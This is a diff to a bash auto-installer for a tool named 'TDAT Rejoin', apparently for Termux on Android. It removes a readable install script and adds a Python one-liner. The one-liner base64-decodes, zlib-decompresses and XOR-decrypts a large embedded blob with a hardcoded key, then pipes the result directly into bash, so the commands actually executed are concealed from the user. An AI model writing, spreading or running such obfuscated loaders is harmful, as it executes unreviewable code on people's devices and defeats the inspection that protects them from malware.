@@ -1,50 +1,72 @@
 #!/bin/bash
 
-C="\033[96m"
-G="\033[92m"
-Y="\033[93m"
-R="\033[91m"
-W="\033[97m"
-B="\033[1m"
-X="\033[0m"
-
-draw_ui() {
-    local step=$1
-    local title="$2"
-    local bar="$3"
-    local pct=$4
-    clear
-    echo -e "${C}${B}╭────────────────────────────────────────────────────╮${X}"
-    echo -e "${C}${B}│            TDAT REJOIN - AUTO INSTALLER            │${X}"
-    echo -e "${C}${B}├────────────────────────────────────────────────────┤${X}"
-    echo -e "${C}│${X}  ${W}Bước hiện tại :${X} ${G}[${step}/3] ${title}${X}"
-    echo -e "${C}│${X}  ${W}Tiến trình    :${X} ${G}${bar}${X} ${W}${pct}%${X}"
-    echo -e "${C}${B}╰────────────────────────────────────────────────────╯${X}"
-    echo ""
-}
-
-draw_ui 1 "Cấp quyền truy cập bộ nhớ..." "[███████░░░░░░░░░░░░░]" 33
-cd ~
-if [ -e "/data/data/com.termux/files/home/storage" ]; then
-    rm -rf /data/data/com.termux/files/home/storage
-fi
-termux-setup-storage
-echo -e "${Y}  [*] Vui lòng bấm 'Cho phép' (Allow) trên thông báo điện thoại...${X}"
-sleep 3
-
-draw_ui 2 "Đang cập nhật & cài đặt Package..." "[██████████████░░░░░░]" 66
-echo -e "${C}  [*] Đang chạy pkg update & upgrade...${X}"
-yes | pkg update > /dev/null 2>&1
-yes | pkg upgrade > /dev/null 2>&1
-
-echo -e "${C}  [*] Đang cài đặt python, curl, procps, tsu...${X}"
-yes | pkg install python curl procps tsu -y > /dev/null 2>&1
-
-draw_ui 3 "Đang tải file Tool-Rejoin.py..." "[███████████████████░]" 95
-mkdir -p /sdcard/Download
-curl -Ls "https://raw.githubusercontent.com/tdat-0303/Tool-Rejoin/refs/heads/main/Tool-Rejoin.py" -o /sdcard/Download/Tool-Rejoin.py > /dev/null 2>&1
-
-clear
-
-echo -e "${G}${B}Đã Hoàn Thành Cài Package & File.${X}"
-echo -e "${Y}HD Chạy Tool: Gõ \"cd /sdcard/Download && python Tool-Rejoin.py\"${X}"
+python3 -c '
+import base64,zlib,sys
+key=bytes([200,180,27,68,115,151,124,151,197,115,251,38,179,29,90,167])
+d=base64.b64decode("""
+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
+""")
+d=zlib.decompress(d)
+d=bytes([b^key[i%16] for i,b in enumerate(d)])
+print(d.decode(), end="")
+' | bash
